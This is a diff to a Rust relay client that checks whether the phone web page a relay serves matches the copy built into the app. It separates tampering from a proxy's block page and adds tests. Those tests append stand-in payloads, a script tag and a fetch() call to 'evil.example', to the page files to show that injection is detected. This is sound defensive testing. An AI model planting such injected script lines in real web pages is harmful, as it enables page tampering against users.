@@ -5,7 +5,7 @@
 //! wants a Windows login.
 
 use crate::utils::http::{self, Method, Response};
-use plumed_relay_protocol::page::{page_path, PAGE, PAGE_VERSION};
+use plumed_relay_protocol::page::{page_path, Asset, PAGE, PAGE_VERSION};
 use plumed_relay_protocol::{
     decode, desktop_inbox_path, encode, phone_inbox_path, Frame, MAX_BODY, PROTOCOL_VERSION,
     ROOMS_PATH, SECRET_HEADER, VERSION_PATH,
@@ -40,6 +40,10 @@ pub enum ClientError {
     /// The relay served a phone page that is not the one embedded in Plumed.
     #[error("{}", PAGE_TAMPERED)]
     PageTampered,
+    /// A page file came back in a form no phone would run (a proxy's block
+    /// page, an error status for a script): not checked, only logged.
+    #[error("phone page not checked: {0}")]
+    PageUnverified(String),
 }
 
 /// Translation key of a [`ClientError::ProtocolMismatch`] when
@@ -63,7 +67,7 @@ pub fn relay_is_newer(relay: &str) -> bool {
 }
 
 /// Translation key of [`ClientError::PageTampered`].
-pub const PAGE_TAMPERED: &str = "The relay served a phone page that differs from the one of its protocol version: it may be compromised. PhoneMic was stopped.";
+pub const PAGE_TAMPERED: &str = "The phone page served by the relay differs from the one built into Plumed: the relay, or a proxy on this network, changed it. PhoneMic was stopped.";
 
 /// What a phone browser sends, so the page check looks like a phone. Only the
 /// headers: the TLS handshake of reqwest (or WinHTTP, on Windows after a
@@ -71,12 +75,56 @@ pub const PAGE_TAMPERED: &str = "The relay served a phone page that differs from
 /// the threat model in protocol_details.md).
 const PHONE_USER_AGENT: &str = "Mozilla/5.0 (Linux; Android 14; Pixel 8) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Mobile Safari/537.36";
 
-/// `Ok` only when the relay served `path` exactly as embedded in Plumed.
-pub fn check_page_answer(path: &str, status: StatusCode, body: &[u8]) -> Result<(), ClientError> {
-    let expected = PAGE.iter().find(|a| a.path == path).map(|a| a.body);
-    match status.is_success() && expected == Some(body) {
-        true => Ok(()),
-        false => Err(ClientError::PageTampered),
+/// One answer of the page check: `Ok` when the relay served `path` exactly
+/// as embedded in Plumed, `PageTampered` when it served something else that a
+/// phone would run as the page, `PageUnverified` when no phone would run it
+/// (see [`phone_would_run`]), so a filtering proxy's block page does not pass
+/// for a compromised relay.
+pub fn check_page_answer(
+    path: &str,
+    status: StatusCode,
+    content_type: Option<&str>,
+    body: &[u8],
+) -> Result<(), ClientError> {
+    let Some(asset) = PAGE.iter().find(|a| a.path == path) else {
+        return Err(ClientError::PageTampered);
+    };
+    match (
+        status.is_success() && asset.body == body,
+        phone_would_run(asset, status, content_type),
+    ) {
+        (true, _) => Ok(()),
+        (false, true) => Err(ClientError::PageTampered),
+        (false, false) => Err(ClientError::PageUnverified(format!(
+            "{path}: HTTP {}, type {}",
+            status.as_u16(),
+            content_type.unwrap_or("none")
+        ))),
+    }
+}
+
+/// Whether a phone browser would use this answer as `asset`, so a relay
+/// serving it to phones could change the page. Errs on the side of yes.
+/// - The HTML (`/`): when typed HTML or XML, or untyped (browsers sniff),
+///   whatever the status (an error page renders too).
+/// - Scripts: every one is a module (`<script type="module">`, `import`,
+///   `audioWorklet.addModule`), which browsers only run from an ok status
+///   with a JavaScript type.
+/// - The stylesheet: when typed `text/css` (the page is in standards mode).
+fn phone_would_run(asset: &Asset, status: StatusCode, content_type: Option<&str>) -> bool {
+    let essence = content_type
+        .map(|t| {
+            t.split(';')
+                .next()
+                .unwrap_or("")
+                .trim()
+                .to_ascii_lowercase()
+        })
+        .unwrap_or_default();
+    match asset.content_type.split(';').next().unwrap_or("") {
+        "text/html" => essence.is_empty() || essence.contains("html") || essence.contains("xml"),
+        "text/css" => essence == "text/css",
+        _ => status.is_success() && essence.contains("script"),
     }
 }
 
@@ -278,17 +326,38 @@ impl RelayClient {
 
     /// Fetches every file of the phone page like a phone would (a fresh
     /// client, phone headers, no room secret) and compares it with the page
-    /// embedded in Plumed.
+    /// embedded in Plumed. Every file is checked even after an unverified
+    /// one, so a tampered file is still caught; each mismatch is logged with
+    /// what came back, to tell a proxy from a relay.
     pub async fn check_page(&self) -> Result<(), ClientError> {
         let http = Self::client(&self.origin, self.timeout, PHONE_USER_AGENT)?;
         let headers = [("accept-language", "fr-FR,fr;q=0.9".to_owned())];
+        let mut unverified = None;
         for asset in PAGE {
             let url = format!("{}{}", self.origin, page_path(PAGE_VERSION, asset.path));
             let resp = http.get(&url, &headers).await?;
             let status = status_of(&resp);
-            check_page_answer(asset.path, status, &bounded_body(resp).await?)?;
+            let content_type = resp.header("content-type").map(str::to_owned);
+            let via_winhttp = resp.via_winhttp();
+            let body = bounded_body(resp).await?;
+            let checked = check_page_answer(asset.path, status, content_type.as_deref(), &body);
+            if checked.is_err() {
+                log::warn!(
+                    "phone page file {} from {}: HTTP {}, type {}, {} bytes (expected {}), via WinHTTP {via_winhttp}",
+                    asset.path,
+                    self.origin,
+                    status.as_u16(),
+                    content_type.as_deref().unwrap_or("none"),
+                    body.len(),
+                    asset.body.len(),
+                );
+            }
+            match checked {
+                Err(e @ ClientError::PageUnverified(_)) => unverified = unverified.or(Some(e)),
+                other => other?,
+            }
         }
-        Ok(())
+        unverified.map_or(Ok(()), Err)
     }
 
     /// Refuses a relay on another protocol version (see [`PROTOCOL_VERSION`]).
@@ -405,19 +474,63 @@ mod tests {
     #[test]
     fn only_the_embedded_page_passes_the_check() {
         let index = &PAGE[0];
-        assert!(check_page_answer(index.path, StatusCode::OK, index.body).is_ok());
+        let html = Some(index.content_type);
+        assert!(check_page_answer(index.path, StatusCode::OK, html, index.body).is_ok());
         let mut tampered = index.body.to_vec();
         tampered.extend_from_slice(b"<script src=//evil.example></script>");
-        for (path, status, body) in [
-            (index.path, StatusCode::OK, &tampered[..]),
-            (index.path, StatusCode::NOT_FOUND, index.body),
-            ("/unknown.js", StatusCode::OK, index.body),
+        for (path, status, content_type, body) in [
+            (index.path, StatusCode::OK, html, &tampered[..]),
+            (index.path, StatusCode::NOT_FOUND, html, index.body),
+            // An error page still renders, and untyped HTML is sniffed
+            (index.path, StatusCode::FORBIDDEN, html, &tampered[..]),
+            (index.path, StatusCode::OK, None, &tampered[..]),
+            ("/unknown.js", StatusCode::OK, html, index.body),
         ] {
+            assert!(
+                matches!(
+                    check_page_answer(path, status, content_type, body),
+                    Err(ClientError::PageTampered)
+                ),
+                "{path} {status} {content_type:?}"
+            );
+        }
+    }
+
+    /// What no phone would run as the page (a proxy blocking a script) is not
+    /// taken for a compromised relay; what a phone would run still is.
+    #[test]
+    fn a_page_file_no_phone_would_run_is_unverified_not_tampered() {
+        let script = PAGE.iter().find(|a| a.path == "/app.js").unwrap();
+        let css = PAGE.iter().find(|a| a.path == "/style.css").unwrap();
+        let block = b"<html>Blocked by your organization</html>".as_slice();
+        let html = Some("text/html; charset=utf-8");
+        for (asset, status, content_type) in [
+            (script, StatusCode::FORBIDDEN, html),
+            (script, StatusCode::OK, html),
+            (script, StatusCode::OK, None),
+            (script, StatusCode::FORBIDDEN, Some(script.content_type)),
+            (css, StatusCode::FORBIDDEN, html),
+            (&PAGE[0], StatusCode::FORBIDDEN, Some("text/plain")),
+        ] {
+            let checked = check_page_answer(asset.path, status, content_type, block);
+            assert!(
+                matches!(checked, Err(ClientError::PageUnverified(_))),
+                "{} {status} {content_type:?}: {checked:?}",
+                asset.path
+            );
+        }
+        let mut tampered = script.body.to_vec();
+        tampered.extend_from_slice(b"fetch('//evil.example');");
+        for content_type in ["text/javascript", "application/javascript; charset=utf-8"] {
             assert!(matches!(
-                check_page_answer(path, status, body),
+                check_page_answer(script.path, StatusCode::OK, Some(content_type), &tampered),
                 Err(ClientError::PageTampered)
             ));
         }
+        assert!(matches!(
+            check_page_answer(css.path, StatusCode::FORBIDDEN, Some("text/css"), block),
+            Err(ClientError::PageTampered)
+        ));
     }
 
     #[test]
